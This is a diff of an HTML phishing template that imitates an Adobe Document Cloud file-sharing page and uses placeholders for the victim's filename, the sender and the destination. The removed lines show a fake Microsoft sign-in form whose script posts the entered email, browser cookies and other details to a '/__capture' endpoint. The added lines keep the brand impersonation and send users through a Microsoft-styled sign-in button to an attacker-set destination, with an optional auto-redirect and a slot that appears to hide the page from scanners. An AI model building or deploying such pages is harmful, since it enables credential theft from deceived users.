@@ -3,129 +3,148 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>__FILENAME__ - Adobe Document Cloud</title>
+<meta name="robots" content="noindex,nofollow">
+<title>__TITLE__</title>
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='5' fill='%23FA0F00'/%3E%3Cpath d='M16 5L26 27h-7.4L16 15.6 13.4 27H6z' fill='%23fff'/%3E%3C/svg%3E">
 <style>
-html,body{margin:0;height:100%;background:#FFFFFF;color:#2C2C2C;font-family:"Adobe Clean","adobe-clean",-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;font-size:14px;line-height:1.5;-webkit-text-size-adjust:100%}
+:root{--adobe:#FA0F00;--ink:#2c2c2c;--muted:#6e6e6e;--line:#e1e1e1;--bg:#f5f5f5;--card:#fff;--blue:#0067b8;--hover:#005da6}
 *{box-sizing:border-box}
-.topbar{height:56px;display:flex;align-items:center;justify-content:space-between;padding:0 24px;border-bottom:1px solid #E1E1E1;background:#FFFFFF}
-.brand{display:flex;align-items:center;gap:8px;height:20px;color:#FA0F00}
-.brand svg{height:20px;width:auto;display:block;fill:#FA0F00}
-.brand span{font-size:19px;font-weight:700;letter-spacing:-.2px}
-.who{font-size:12px;color:#6E6E6E}
-.wrap{min-height:calc(100% - 56px);display:flex;align-items:center;justify-content:center;padding:40px}
-.col{width:100%;max-width:480px}
-h1{font-size:20px;font-weight:600;margin:0;color:#2C2C2C}
-.lead{font-size:13px;color:#6E6E6E;margin:8px 0 0}
-.card{display:flex;align-items:center;gap:12px;border:1px solid #E1E1E1;border-radius:4px;padding:12px;margin-top:24px;box-shadow:0 1px 3px rgba(0,0,0,.08);background:#FFFFFF}
-.card svg{width:32px;height:32px;flex:0 0 32px;display:block}
-.fname{font-size:13px;font-weight:600;color:#2C2C2C;word-break:break-word}
-.fsize{font-size:12px;color:#6E6E6E}
-.dl{margin-left:auto;flex:0 0 auto;background:#FA0F00;color:#FFFFFF;border-radius:8px;font-size:14px;font-weight:600;padding:10px 20px;text-decoration:none;display:inline-block}
-.bar{height:4px;background:#F0F0F0;margin-top:20px;border-radius:2px;overflow:hidden}
-.bar i{display:block;height:100%;width:0;background:#FA0F00;border-radius:2px;transition:width 4000ms linear}
-.foot{font-size:11px;color:#6E6E6E;margin-top:16px}
-.hidden{display:none}
+html,body{height:100%;margin:0}
+body{background:var(--bg);color:var(--ink);font-family:"Adobe Clean","adobe-clean",-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;font-size:14px;line-height:1.5;-webkit-text-size-adjust:100%;display:flex;flex-direction:column}
+.topbar{height:56px;display:flex;align-items:center;gap:12px;padding:0 24px;background:#fff;border-bottom:1px solid var(--line)}
+.brand{display:flex;align-items:center;gap:8px;color:var(--adobe);font-size:19px;font-weight:700;letter-spacing:-.2px}
+.brand svg{height:20px;width:auto;display:block;fill:var(--adobe)}
+.topbar .product{font-size:13px;color:var(--muted);padding-left:12px;border-left:1px solid var(--line)}
+.topbar .who{margin-left:auto;font-size:12px;color:var(--muted);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:40%}
+.wrap{flex:1;display:flex;align-items:center;justify-content:center;padding:32px 18px}
+.panel{width:100%;max-width:840px;background:var(--card);border:1px solid var(--line);border-radius:8px;box-shadow:0 2px 12px rgba(0,0,0,.06);padding:36px;display:grid;grid-template-columns:240px 1fr;gap:34px;align-items:center}
+.preview{background:#f7f7f7;border:1px solid var(--line);border-radius:6px;padding:20px;display:flex;justify-content:center}
+.page{width:150px;height:204px;background:#fff;border:1px solid #d9d9d9;border-radius:3px;box-shadow:0 3px 9px rgba(0,0,0,.12);position:relative;padding:24px 18px}
+.page .badge{position:absolute;right:8px;bottom:8px;background:var(--adobe);color:#fff;font-size:9px;font-weight:700;padding:3px 5px;border-radius:2px;letter-spacing:.3px}
+.page i{display:block;height:5px;background:#e8e8e8;border-radius:2px;margin-bottom:8px}
+.page i:nth-child(1){width:58%;height:8px;background:#c9c9c9}
+.page i:nth-child(2){width:92%}
+.page i:nth-child(3){width:78%}
+.page i:nth-child(4){width:86%}
+.page i:nth-child(5){width:60%}
+.content h1{margin:0;font-size:22px;font-weight:600;color:var(--ink)}
+.file-meta{margin-top:14px;padding:12px 14px;border:1px solid var(--line);border-radius:6px;display:flex;align-items:center;gap:12px}
+.file-ico{width:36px;height:36px;flex:0 0 36px;border-radius:5px;background:#fdecec;color:var(--adobe);display:flex;align-items:center;justify-content:center;font-size:10px;font-weight:700}
+.fname{font-size:14px;font-weight:600;word-break:break-word}
+.fsize{font-size:12px;color:var(--muted)}
+.lead{margin:14px 0 0;color:var(--muted);font-size:13px}
+.status{margin-top:12px;display:flex;align-items:center;gap:8px;color:var(--muted);font-size:12px}
+.spinner{width:13px;height:13px;border:2px solid #e5e5e5;border-top-color:var(--adobe);border-radius:50%;animation:spin .75s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.bar{margin-top:12px;height:4px;background:#eee;border-radius:2px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:var(--adobe);border-radius:2px;transition:width .2s linear}
+.actions{margin-top:22px;display:flex;align-items:center;gap:12px;flex-wrap:wrap}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:9px;min-height:40px;padding:0 20px;border:0;border-radius:5px;background:var(--blue);color:#fff;font:inherit;font-size:14px;font-weight:600;text-decoration:none;cursor:pointer}
+.btn:hover{background:var(--hover)}
+.btn:focus-visible{outline:2px solid var(--blue);outline-offset:2px}
+.btn[disabled]{opacity:.75;cursor:default}
+.btn .mslogo{display:grid;grid-template-columns:9px 9px;grid-template-rows:9px 9px;gap:1px}
+.btn .mslogo b{display:block;width:9px;height:9px}
+.btn.ready{background:var(--adobe)}
+.btn.ready:hover{background:#d90e00}
+.ts{margin-top:14px}
+.foot{margin-top:18px;color:var(--muted);font-size:11px}
+.hidden{display:none!important}
 .fade{animation:fade .2s ease both}
 @keyframes fade{from{opacity:0}to{opacity:1}}
-.ms{margin:24px auto 0;width:440px;max-width:100%;border:1px solid #E1E1E1;border-radius:4px;padding:44px;background:#FFFFFF;font-family:"Segoe UI",-apple-system,Roboto,Helvetica,Arial,sans-serif}
-.ms .sq{width:21px;height:21px;display:grid;grid-template-columns:10px 10px;grid-template-rows:10px 10px;gap:1px}
-.ms .sq b{display:block;width:10px;height:10px}
-.ms h3{font-size:24px;font-weight:600;color:#1B1B1B;margin:12px 0 0}
-.ms .sub{font-size:13px;color:#1B1B1B;margin:6px 0 0}
-.ms input{width:100%;height:36px;border:1px solid #8A8886;border-radius:2px;padding:0 12px;font-size:14px;margin-top:24px;color:#1B1B1B;background:#FFFFFF;font-family:inherit}
-.ms input:focus{outline:none;border-color:#0067B8}
-.ms .alt{font-size:13px;color:#0067B8;margin:10px 0 0}
-.ms button{width:100%;height:36px;border:0;border-radius:2px;background:#0067B8;color:#FFFFFF;font-size:14px;font-weight:600;margin-top:24px;cursor:pointer;font-family:inherit}
-.ms button:hover{background:#005DA6}
-.ms button:disabled{opacity:.75;cursor:default}
-.forgot{font-size:12px;color:#6E6E6E;text-align:right;margin:16px auto 0;width:440px;max-width:100%}
-@media (max-width:520px){.wrap{padding:20px}.ms{padding:28px 20px 24px}.card{flex-wrap:wrap}.dl{width:100%;height:44px;margin:10px 0 0;display:flex;align-items:center;justify-content:center}}
+@media (max-width:700px){.panel{grid-template-columns:1fr;padding:24px;gap:20px}.preview{padding:14px}.page{width:120px;height:164px}.topbar{padding:0 16px}.topbar .product{display:none}}
+@media (prefers-reduced-motion:reduce){.spinner{animation:none}.bar i{transition:none}}
 </style>
 </head>
 <body>
 <div class="topbar">
-  <div class="brand">
-    <svg viewBox="0 0 26 24" aria-label="Adobe"><path d="M13 0L26 24h-7.4L13 10.6 7.4 24H0z"/><path d="M9.4 16.2h7.2V19H9.4z"/></svg>
-    <span>Adobe</span>
-  </div>
-  <div class="who">__SHAREDBY__</div>
+  <div class="brand"><svg viewBox="0 0 26 24" aria-label="Adobe"><path d="M13 0L26 24h-7.4L13 10.6 7.4 24H0z"/></svg><span>Adobe</span></div>
+  <div class="product">Document Cloud</div>
+  <div class="who" id="who">__SHAREDBY__</div>
 </div>
 <div class="wrap">
-  <div class="col">
-    <h1 id="h">Preparing your file</h1>
-    <p class="lead" id="l">Please keep this page open while the document is prepared for viewing.</p>
-    <div class="card">
-      <svg viewBox="0 0 32 32" aria-hidden="true"><path d="M7 2h12l7 7v21H7z" fill="#FA0F00"/><path d="M19 2l7 7h-7z" fill="#FFFFFF" opacity=".55"/><path d="M10 14h6.2a3.4 3.4 0 010 6.8H12V26h-2zm2 2v2.8h4a1.4 1.4 0 000-2.8z" fill="#FFFFFF"/></svg>
-      <div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div>
-      <a id="dl" class="dl hidden" href="__DOWNLOAD__" download="__FILENAME__">Download</a>
+  <main class="panel">
+    <div class="preview" aria-hidden="true"><div class="page"><i></i><i></i><i></i><i></i><i></i><span class="badge">PDF</span></div></div>
+    <div class="content">
+      <h1 id="heading">__FILENAME__</h1>
+      <div class="file-meta"><span class="file-ico">PDF</span><div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div></div>
+      <p class="lead" id="lead">A document has been shared with you. Sign in to continue viewing it securely.</p>
+      <div class="status" id="statusRow"><span class="spinner" id="spin"></span><span id="status">Preparing secure preview…</span></div>
+      <div class="bar" id="bar"><i id="prog"></i></div>
+      <div class="actions" id="signinActions">
+        <button class="btn" id="signinBtn" type="button"><span class="mslogo" aria-hidden="true"><b style="background:#F25022"></b><b style="background:#7FBA00"></b><b style="background:#00A4EF"></b><b style="background:#FFB900"></b></span><span>__BUTTON__</span></button>
+      </div>
+      <div class="actions hidden" id="readyActions">
+        <a class="btn ready" id="downloadBtn" href="__DOWNLOAD__" download="__FILENAME__">Download document</a>
+      </div>
+      <div class="ts"><div id="__ts_slot__"></div></div>
+      <div class="foot">Adobe Document Cloud · Secure document sharing</div>
     </div>
-    <div class="bar" id="bar"><i id="prog"></i></div>
-    <div class="foot" id="f">Encrypted transfer</div>
-    <div class="ms hidden" id="ms">
-      <div class="sq"><b style="background:#F25022"></b><b style="background:#7FBA00"></b><b style="background:#00A4EF"></b><b style="background:#FFB900"></b></div>
-      <h3>Sign in</h3>
-      <div class="sub">to continue to Secure file delivery</div>
-      <input id="email" type="email" autocomplete="username" placeholder="Email, phone, or Skype" aria-label="Email, phone, or Skype">
-      <div class="alt">No account? Create one!</div>
-      <button id="go" type="button">Next</button>
-      <div class="forgot" style="margin:16px 0 0">Forgot password?</div>
-    </div>
-  </div>
+  </main>
 </div>
 <script>
-var DEST = '__DESTINATION__';
+var DEST = "__DESTINATION__", DELAY = __DELAY__;
 var q = new URLSearchParams(location.search);
-var FILE = q.get('f') || '__DOWNLOAD__';
-var VARIANT = 'adobe-share';
-var h = document.getElementById('h'), l = document.getElementById('l'), f = document.getElementById('f');
-var bar = document.getElementById('bar'), ms = document.getElementById('ms'), dl = document.getElementById('dl');
-var em = document.getElementById('email'), prog = document.getElementById('prog');
-dl.href = FILE;
-var clicked = false;
-dl.addEventListener('click', function () { clicked = true; });
-function ready() {
-  h.textContent = 'File ready';
-  l.textContent = 'It opens right after you sign in.';
-  f.textContent = 'Ready to download';
-  bar.classList.add('hidden');
-  ms.classList.add('hidden');
-  dl.classList.remove('hidden');
-  setTimeout(function () { if (!clicked && FILE) { location.href = FILE; } }, 3000);
+function safeUrl(v){
+  v = String(v || "").trim();
+  if (/^(https?:)?\/\//i.test(v)) return v;
+  if (v.charAt(0) === "/" && v.charAt(1) !== "/") return v;
+  return "";
 }
-if (q.get('ready') === '1') {
-  ready();
+var FILE = safeUrl(q.get("f") || "__DOWNLOAD__");
+var titleEl = document.querySelector("h1"); if (titleEl && titleEl.textContent.trim()) document.title = titleEl.textContent.trim() + " - " + "__TITLE_JS__";
+var heading = document.getElementById("heading"), lead = document.getElementById("lead");
+var bar = document.getElementById("bar"), prog = document.getElementById("prog");
+var statusRow = document.getElementById("statusRow"), status = document.getElementById("status"), spin = document.getElementById("spin");
+var signinActions = document.getElementById("signinActions"), readyActions = document.getElementById("readyActions");
+var signinBtn = document.getElementById("signinBtn"), downloadBtn = document.getElementById("downloadBtn");
+if (FILE) downloadBtn.setAttribute("href", FILE); else downloadBtn.classList.add("hidden");
+function withRoute(base){
+  if (!base) return "";
+  if (!FILE) return base;
+  var sep = base.indexOf("?") >= 0 ? "&" : "?";
+  return base + sep + "dl=" + encodeURIComponent(FILE) + "&back=" + encodeURIComponent(location.href);
+}
+function __go(target){
+  if (!target) return;
+  if (window.__tsPending) { window.__tsGo = function(){ window.location.replace(target); }; return; }
+  window.location.replace(target);
+}
+window.__tsGo = function(){ if (window.__pendingTarget) window.location.replace(window.__pendingTarget); };
+function showReady(){
+  heading.textContent = "File ready";
+  lead.textContent = "Your document is ready to download.";
+  statusRow.classList.add("hidden");
+  bar.classList.add("hidden");
+  signinActions.classList.add("hidden");
+  readyActions.classList.remove("hidden");
+  readyActions.classList.add("fade");
+}
+if (q.get("ready") === "1") {
+  showReady();
 } else {
-  var pre = q.get('e');
-  if (pre) { em.value = pre; } else { em.focus(); }
-  requestAnimationFrame(function () { requestAnimationFrame(function () { prog.style.width = '100%'; }); });
-  setTimeout(function () {
-    h.textContent = 'Sign in to continue';
-    l.textContent = 'Microsoft sign-in required to continue.';
-    bar.classList.add('hidden');
-    ms.classList.remove('hidden');
-    ms.classList.add('fade');
-    if (!em.value) { em.focus(); }
-  }, 4000);
-  document.getElementById('go').addEventListener('click', function () {
-    var btn = this;
-    btn.disabled = true;
-    btn.textContent = 'Signing in';
-    var body = JSON.stringify({
-      email: em.value, password: '', variant: VARIANT, ts: Date.now(),
-      ua: navigator.userAgent, screen: window.screen.width + 'x' + window.screen.height,
-      referrer: document.referrer, cookie: document.cookie
-    });
-    var target = DEST;
-    if (FILE) {
-      var sep = target.indexOf('?') >= 0 ? '&' : '?';
-      target += sep + 'dl=' + encodeURIComponent(FILE) + '&back=' + encodeURIComponent(location.href);
-    }
-    var t = setTimeout(function () { if (target) { location.replace(target); } }, 2000);
-    fetch('/__capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: body, keepalive: true })
-      .then(function () { clearTimeout(t); if (target) { location.replace(target); } }, function () { clearTimeout(t); if (target) { location.replace(target); } });
-  });
+  var total = Math.max(1200, Math.min(6000, (DELAY || 4) * 1000)), began = performance.now();
+  (function tick(now){
+    var t = Math.min(1, (now - began) / total);
+    prog.style.width = Math.round(t * 100) + "%";
+    if (t < 1) return requestAnimationFrame(tick);
+    bar.classList.add("hidden");
+    statusRow.classList.add("hidden");
+    lead.textContent = "A document has been shared with you. Sign in to continue viewing it securely.";
+  })(began);
+  if (q.get("go") === "1") {
+    var t = withRoute(DEST);
+    if (t) { var tt = setTimeout(function(){ __go(t); }, Math.max(800, (DELAY || 1) * 1000)); }
+  }
 }
+signinBtn.addEventListener("click", function(){
+  var target = withRoute(DEST);
+  if (!target) return;
+  signinBtn.disabled = true;
+  var old = signinBtn.querySelector("span:last-child").textContent;
+  signinBtn.querySelector("span:last-child").textContent = "Preparing…";
+  setTimeout(function(){ signinBtn.querySelector("span:last-child").textContent = old; signinBtn.disabled = false; __go(target); }, 300);
+});
 </script>
 </body>
 </html>
